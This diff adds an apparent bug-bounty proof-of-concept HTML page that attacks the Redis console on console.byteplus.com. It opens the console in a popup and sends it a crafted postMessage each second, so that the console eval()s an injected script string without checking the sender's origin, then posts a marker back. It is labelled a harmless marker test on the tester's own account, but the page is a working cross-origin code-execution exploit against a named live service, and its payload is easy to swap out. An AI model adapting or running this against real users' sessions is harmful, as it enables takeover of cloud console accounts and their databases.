@@ -1,0 +1,30 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>Marker page: console.byteplus.com Redis console postMessage eval</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>Attacker page (another origin)</h1>
+<p>Intent 21577 marker test for the Redis database console on console.byteplus.com. Own test account only. One click opens the console route and posts a message once per second. The console eval()s <code>observerTarget</code> without checking the sender origin and sets <code>window.__bzm=1</code> then posts its address back here. Nothing is collected.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log"></pre>
+<script>
+var ORIGIN = 'https://console.byteplus.com';
+var TARGET = ORIGIN + '/db/region:db+ap-southeast-1/redis/list?projectName=default';
+var MSG = { from: 'iaas-dev-platform', switchConfig: {
+  observerTarget: '(window.__bzm=1,window.opener.postMessage({mark:"redis:"+location.origin+location.pathname},"*")),document.documentElement',
+  configs: [{ switch: true, js: [{ content: '0' }] }]
+} };
+var log = document.getElementById('log'), timer;
+window.addEventListener('message', function (e) {
+  if (e.data && e.data.mark) log.textContent += 'mark from ' + e.origin + ': ' + e.data.mark + '\n';
+});
+document.getElementById('go').onclick = function () {
+  var w = window.open(TARGET, 'bz_redis_marker'), n = 0;
+  log.textContent = w ? 'target opened, sending message\n' : 'popup blocked\n';
+  if (!w) return;
+  timer = setInterval(function () {
+    if (w.closed || ++n > 30) return clearInterval(timer);
+    w.postMessage(MSG, ORIGIN);
+  }, 1000);
+};
+</script>
+</body></html>
